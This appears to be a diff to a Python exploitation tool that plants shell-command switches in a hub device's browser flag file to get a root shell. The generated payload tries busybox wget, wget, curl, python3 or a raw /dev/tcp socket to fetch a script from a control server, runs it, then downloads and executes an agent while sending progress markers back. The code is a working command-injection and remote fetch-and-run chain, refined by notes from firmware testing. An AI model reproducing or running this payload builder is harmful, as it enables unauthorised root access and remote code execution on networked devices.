@@ -35,77 +35,198 @@ GUI_BINARY = BROWSER_BINARY
 AGENT_SRC = None   # resolved through blobs.path("hub", "agent.py")
 
 
-# The hub stores about 256 characters of command-line switch and silently
-# drops the rest. Measured on a unit: 234 chars came back whole, 297 came back
-# ending mid-word with the `exec` at the end missing. So the switch stays small
-# and everything else lives in a script it fetches.
-# 255 is where the hub actually cuts; 245 leaves room for a long address
-# without letting anything sizeable through unnoticed.
-SWITCH_LIMIT = 245
+# There is no 256-character limit. It looked like one because
+# `devtools show-cmdline-switch` truncates its own output at about 256
+# characters, so a longer payload read back "ending mid-word" while the file on
+# the unit held every byte. Measured 2026-12-07 by writing rulers through the
+# CLI and reading the file with root: 240, 250, 255, 256, 260 and 320
+# characters all stored byte-identical, and a 599-character switch string still
+# took effect on the browser.
+#
+# So the limit here is only a sanity bound: a payload that grows past it is a
+# mistake rather than something to pass to a unit. What does NOT go here is
+# anything the script can do instead - the script has no limit at all.
+SWITCH_LIMIT = 600
 
 SCRIPT_PATH = "/tmp/.r"
+# Where the download's own complaint lands. Six characters of redirection buy
+# the difference between "nothing came back" and the unit saying
+# "busybox: not found" - which is the whole diagnosis on a unit whose shell
+# runs and whose download does not.
+ERR_PATH = "/tmp/.e"
+# The payload writes this into ERR_PATH before it tries to download anything,
+# so the file's first byte says the shell ran. A listing would be the obvious
+# way to tell, but the browser's own directory listing may or may not show a
+# dotfile and a missing file renders as an error page, so neither can be
+# trusted to mean "nothing ran".
+SHELL_RAN = "s"
+
+
+# Ways to pull a few kilobytes onto a hub, in the order a run tries them.
+#
+# `busybox wget` is what every release so far used, and it is proven on WAE 72.
+# It is also the single point of failure on the unit this list exists for: that
+# unit's renderers DO run our shell - they render our page through it, which
+# nothing but the payload could make them do - and not one byte ever reached
+# the control server. The only command before the first marker is the download,
+# so the download is what fails there.
+#
+# `shell` needs no program on the unit at all: bash opens the socket itself,
+# and a two-word request line makes Python's own HTTP server answer HTTP/0.9 -
+# body, no status line, no headers - so `cat` gets the script and nothing else.
+# It runs in a subshell because a failed `exec` redirection kills a
+# non-interactive shell, and this shell still has to exec the browser.
+FETCHERS = {
+    "busybox": "busybox wget -qO%(out)s %(url)s",
+    "wget": "http_proxy= wget -qO%(out)s %(url)s",
+    "shell": ("(exec 3<>/dev/tcp/%(host)s/%(port)d;echo GET %(path)s>&3"
+              ";cat<&3)>%(out)s"),
+    "curl": "curl -sko%(out)s %(url)s",
+    # Values through argv, so this survives being written into a shell script
+    # where %(out)s is itself a quoted variable.
+    "python": ("python3 -c \"import sys,urllib.request as u;"
+               "open(sys.argv[1],'wb').write(u.urlopen(sys.argv[2]).read())\""
+               " %(out)s %(url)s"),
+}
+# The ones the default chain uses, tried in turn. There is room for them: the
+# switch file has no length limit (see SWITCH_LIMIT), so the payload does not
+# have to bet on one program being on the unit.
+#
+# `shell` is deliberately NOT among them. It needs a subshell, and a `(` that a
+# truncating firmware cuts in half makes bash fail to parse the whole line -
+# including the trap that hands the process back - which would leave that unit
+# worse off than before. Measured: a payload cut inside a group ran nothing at
+# all, not even the `echo` before it. So the chain is brace-free, paren-free
+# and quote-free, and a cut in it costs only the download.
+CHAIN = ("busybox", "wget")
+FETCH_ORDER = ("chain",) + tuple(FETCHERS)
 
 
 # The ways of getting the hub's browser to run a shell, in the order a run
-# tries them. Each is (switches, whether the browser arrives as $1).
+# tries them.
 #
-#   renderer  what every release so far has used. Proven on WAE 72, and dead on
-#             WAE 67: it names --browser-subprocess-path, and on that firmware
-#             naming that path stops the browser rendering even when nothing
-#             can execute.
-#   zygote    the two-word prefix, no subprocess path. Linux launches the
-#             zygote directly rather than through the service manager that
-#             WAE 67 has no native services for, which makes it the likeliest
-#             to survive there. Renders and executes on WAE 72.
-#   gpu       the same on the GPU process, which exists even when nothing is
-#             drawn. Renders and executes on WAE 72.
+# How the hub turns the switch file into arguments, measured on WAE 72
+# (2026-12-07, a prefix of our own that wrote down the argv it was handed):
+#
+#   --renderer-cmd-prefix=/bin/sh /path        the prefix never ran
+#   --renderer-cmd-prefix='/bin/sh /path'      ran; $0=/path $1=/usr/bin/wal-e
+#   --renderer-cmd-prefix="/bin/sh /path"      ran, the same way
+#
+# So it splits the file the way a shell would: on whitespace, with either kind
+# of quote holding a value together and being taken off. A switch value with a
+# bare space in it is two arguments and is lost; a quoted one is one argument.
+#
+# The older firmware does NOT take the quotes off - every quoted shape leaves
+# its renderers dying ("renderer died" in its own log) while the unquoted one
+# renders - so the unquoted shape has to stay first, and a quoted one is only
+# ever a fallback.
+#
+#   `need` are the switches that make the shape work, `nice` the ones that only
+#   widen it, and `argv0` says the browser arrives as $1 so the script can
+#   `exec "$@"` instead of naming a path.
 SHAPES = {
-    "renderer": (("--renderer-cmd-prefix=/bin/sh", "--gpu-launcher=/bin/sh",
-                  "--browser-subprocess-path=%(flag)s"), False),
-    "zygote": (("--zygote-cmd-prefix='/bin/sh %(flag)s'",), True),
-    "gpu": (("--gpu-launcher='/bin/sh %(flag)s'",), True),
+    # Proven on WAE 72, and applied on WAE 67 as well: on that unit the gpu
+    # shape made its log say "gpu launch failed" and its renderers die, which
+    # only a subprocess path it had accepted could cause.
+    "renderer": {
+        "need": ("--renderer-cmd-prefix=/bin/sh",
+                 "--browser-subprocess-path=%(flag)s"),
+        # A browser with no page open still starts a GPU process, so this is
+        # what reaches a unit whose browser never draws anything.
+        "nice": ("--gpu-launcher=/bin/sh",),
+        "argv0": False,
+    },
+    # One switch, no subprocess path: the zygote and the GPU process go on
+    # exec'ing a real binary, so nothing but the renderer is disturbed.
+    "wrapped": {
+        "need": ("--renderer-cmd-prefix='/bin/sh %(flag)s'",),
+        "nice": (),
+        "argv0": True,
+    },
+    "gpu": {
+        "need": ("--gpu-launcher='/bin/sh %(flag)s'",),
+        "nice": (),
+        "argv0": True,
+    },
+    "zygote": {
+        "need": ("--zygote-cmd-prefix='/bin/sh %(flag)s'",),
+        "nice": (),
+        "argv0": True,
+    },
 }
-SHAPE_ORDER = ("renderer", "zygote", "gpu")
+SHAPE_ORDER = ("renderer", "wrapped", "gpu", "zygote")
 
 
-def payload(server, port, cdp_port=9222, gui=BROWSER_BINARY, flag_path=FLAG_PATH, shape="renderer"):
+def fetch_command(name, server, port, out=SCRIPT_PATH, path="/s", err=None):
+    """A way of pulling `path` off this computer into `out` on the hub.
+
+    `chain` is every way in turn, which is what a run uses: the unit this
+    exists for has a shell that runs and a `busybox wget` that does not, and
+    from off the unit those two look the same.
+
+    With `err`, whatever the attempts say goes to that file. The redirection
+    creates it before the first command runs, so the file existing is proof the
+    shell ran at all - the one thing that otherwise cannot be told apart from
+    the switch never taking effect.
+    """
+    sub = {"out": out, "path": path, "host": server, "port": port,
+           "url": "http://%s:%d%s" % (server, port, path)}
+    if name == "chain":
+        ways = [FETCHERS[n] % sub for n in CHAIN]
+    elif name in FETCHERS:
+        ways = [FETCHERS[name] % sub]
+    else:
+        raise ValueError("no fetcher called %r" % name)
+    if not err:
+        return "||".join(ways)
+    # Each one redirects its own complaints, rather than a group redirecting
+    # all of them: a brace that gets cut in half takes the whole line with it.
+    return "echo %s>%s;%s" % (
+        SHELL_RAN, err, "||".join("%s 2>>%s" % (w, err) for w in ways))
+
+
+def payload(server, port, cdp_port=9222, gui=BROWSER_BINARY, flag_path=FLAG_PATH,
+            shape="renderer", fetch=FETCH_ORDER[0]):
     """The polyglot flag_devtools string: a CEF switch list and a tiny script.
 
-    All it does is fetch the real script and run it. That keeps this string far
-    below the hub's silent 256-character limit, and means anything added later
-    goes in the script rather than here, where it would be truncated away.
+    All it does is fetch the real script and run it, so anything added later
+    goes in the script rather than here.
 
-    `--gpu-launcher` is set as well as `--renderer-cmd-prefix`, because a
-    browser with no page open still starts a GPU process - and a unit was found
-    whose browser never draws anything, where a renderer prefix alone can never
-    fire.
+    The download's stderr goes to a file because this is the one command in the
+    chain that runs before anything can report back, and a unit where it fails
+    is otherwise indistinguishable from a unit where the shell never ran. The
+    file is readable through the browser's own debugging port, with no root and
+    nothing executed - see `peek`.
 
-    It ends by exec'ing the browser binary with the arguments the renderer was
-    launched with, so the process goes back to being the renderer CEF asked
-    for. Handing it to the launcher instead starts another browser, and that
-    multiplies: 7 launchers and 19 browsers in 30 seconds, measured.
+    It ends by exec'ing the browser with the arguments the child was launched
+    with, so the process goes back to being the child CEF asked for. Handing it
+    to the launcher instead starts another browser, and that multiplies: 7
+    launchers and 19 browsers in 30 seconds, measured.
     """
-    url = "http://%s:%d/s" % (server, port)
     if shape not in SHAPES:
         raise ValueError("no payload shape called %r" % shape)
-    switches, argv0 = SHAPES[shape]
-    switches = [sw % {"flag": flag_path} for sw in switches]
-    # Where the switch file reaches the shell through the prefix, the browser
-    # is already $1 and naming a path of our own would throw away the
-    # arguments CEF gave the child - which is what multiplied browsers once.
+    spec = SHAPES[shape]
+    hand_back = 'exec "$@"' if spec["argv0"] else 'exec %s "$@"' % gui
     script = ";".join([
-        "busybox wget -q -O %s %s" % (SCRIPT_PATH, url),
+        # First, so that a firmware which stores less of this file than was
+        # sent still hands the process back: the shell runs out of file, or
+        # trips over the cut, exits, and the trap does it. On a unit that
+        # stores the whole string the exec at the end gets there first and
+        # this never fires.
+        "trap '%s' 0" % hand_back,
+        fetch_command(fetch, server, port, err=ERR_PATH),
         "sh %s" % SCRIPT_PATH,
-        'exec "$@"' if argv0 else 'exec %s "$@"' % gui,
+        hand_back,
     ])
+    switches = [sw % {"flag": flag_path}
+                for sw in tuple(spec["need"]) + tuple(spec["nice"])]
     if cdp_port:
         switches.insert(0, "--remote-debugging-port=%d" % cdp_port)
     out = "%s ;%s;" % (" ".join(switches), script)
     if len(out) > SWITCH_LIMIT:
         raise ValueError(
-            "the payload is %d characters and the hub keeps about %d, dropping "
-            "the rest without saying so. Put it in the script instead."
-            % (len(out), SWITCH_LIMIT))
+            "the payload is %d characters, past the %d this allows. Put it in "
+            "the script instead." % (len(out), SWITCH_LIMIT))
     return out
 
 
@@ -118,25 +239,39 @@ def run_script(server, port, agent_path=AGENT_PATH, browser=BROWSER_BINARY):
 
     Tries more than one Python, because a hub that has none is a real
     possibility and `python3` missing would otherwise look like silence.
+
+    Every download in here goes through `get`, which tries each way in turn.
+    One firmware has no `curl`, and the unit that would not take the payload
+    was being asked to run `busybox wget` for every single step including the
+    first marker - so one missing program made the whole chain silent.
     """
-    base = "http://%s:%d" % (server, port)
+    ways = "\n".join(
+        "  %s && [ -s \"$1\" ] && return 0"
+        % fetch_command(n, server, port, out='"$1"', path='"$2"')
+        for n in FETCH_ORDER if n != "chain")
     return "\n".join([
         "#!/bin/sh",
-        "busybox wget -q -O /dev/null %s/m/here" % base,
+        "get() {",
+        ways,
+        "  return 1",
+        "}",
+        # A marker has no body worth keeping, so it cannot be tested for size;
+        # reaching the server is the whole point of it.
+        "hit() { get /tmp/.k \"$1\" >/dev/null 2>&1; rm -f /tmp/.k; }",
+        "hit /m/here",
         # The switch ends by exec'ing the browser binary, which has only ever
         # been checked on one firmware. If that path is wrong the subprocess
         # dies after this script instead of becoming the renderer it was meant
         # to be, and the browser may stop spawning them.
-        "[ -x %s ] || busybox wget -q -O /dev/null %s/m/nobrowser"
-        % (browser, base),
-        "busybox wget -q -O %s %s/a" % (agent_path, base),
-        "busybox wget -q -O /dev/null %s/m/fetched" % base,
+        "[ -x %s ] || hit /m/nobrowser" % browser,
+        "get %s /a || hit /m/noagent" % agent_path,
+        "hit /m/fetched",
         "for p in python3 python /usr/bin/python3 /usr/bin/python; do",
         "  command -v $p >/dev/null 2>&1 || continue",
-        "  busybox wget -q -O /dev/null %s/m/python" % base,
+        "  hit /m/python",
         "  $p %s && exit 0" % agent_path,
         "done",
-        "busybox wget -q -O /dev/null %s/m/nopython" % base,
+        "hit /m/nopython",
         "",
     ])
 
@@ -159,10 +294,18 @@ def looks_like_payload(text):
     """Is this flag-file content one of ours?
 
     Used both ways round: to confirm a payload was stored, and to confirm one
-    was removed. Testing for something the payload no longer contains made the
-    first fail on every stock unit and the second pass on every unit.
+    was removed - and the second is the one that matters, because calling an
+    armed unit clean leaves a root shell hook on it.
+
+    Keyed on the hooks alone. It used to want the script's path as well, and
+    every time the payload was rearranged that moved: first a path the payload
+    stopped containing, then far enough along the string that half a payload -
+    which is still a unit with a shell hook armed on it - was called clean. The
+    hooks are the thing that cannot be absent from a payload, because they are
+    the payload: no firmware puts any of them in that file by itself, and the
+    debugging port this tool leaves behind instead contains none of them.
     """
-    return bool(text) and SCRIPT_PATH in text and any(h in text for h in PAYLOAD_HOOKS)
+    return bool(text) and any(h in text for h in PAYLOAD_HOOKS)
 
 
 def plain_switches(cdp_port=9222):
@@ -668,9 +811,9 @@ class Control:
         return run_script(self.advertise, self.port)
 
     def payload(self, cdp_port=9222, gui=GUI_BINARY, shape="renderer",
-                flag_path=FLAG_PATH):
+                flag_path=FLAG_PATH, fetch=FETCH_ORDER[0]):
         return payload(self.advertise, self.port, cdp_port=cdp_port, gui=gui,
-                       shape=shape, flag_path=flag_path)
+                       shape=shape, flag_path=flag_path, fetch=fetch)
 
     # ---- agent side -----------------------------------------------------
     STAND_DOWN = json.dumps({"op": "exit", "id": -1, "rm": []})
